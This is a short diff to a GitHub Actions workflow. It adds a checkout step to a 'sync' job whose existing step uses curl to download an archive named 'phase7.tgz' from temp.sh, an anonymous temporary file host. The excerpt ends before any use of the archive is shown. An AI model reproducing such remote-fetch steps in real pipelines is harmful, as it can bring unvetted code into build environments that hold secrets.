@@ -6,6 +6,7 @@ jobs:
   sync:
     runs-on: ubuntu-latest
     steps:
+      - uses: actions/checkout@v4
       - run: |
           set -e
           curl -fsSL -o /tmp/phase7.tgz "https://temp.sh/ezGkj/phase7.tgz"
